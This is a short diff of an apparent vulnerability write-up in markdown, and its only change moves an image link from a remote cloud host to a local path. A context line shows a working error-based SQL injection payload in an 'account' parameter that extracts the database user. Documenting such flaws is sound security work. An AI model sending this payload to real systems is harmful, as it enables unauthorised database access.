@@ -27,4 +27,4 @@ Content-Length: 90
 account=') AND GTID_SUBSET(CONCAT(0x7e,(SELECT (ELT(5597=5597,user()))),0x7e),5597)-- HZLK
 ```
 
-![image-20240616191544376](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202406161915424.png)
+![image-20240616191544376](images/3f0Gg202406161915424.png)
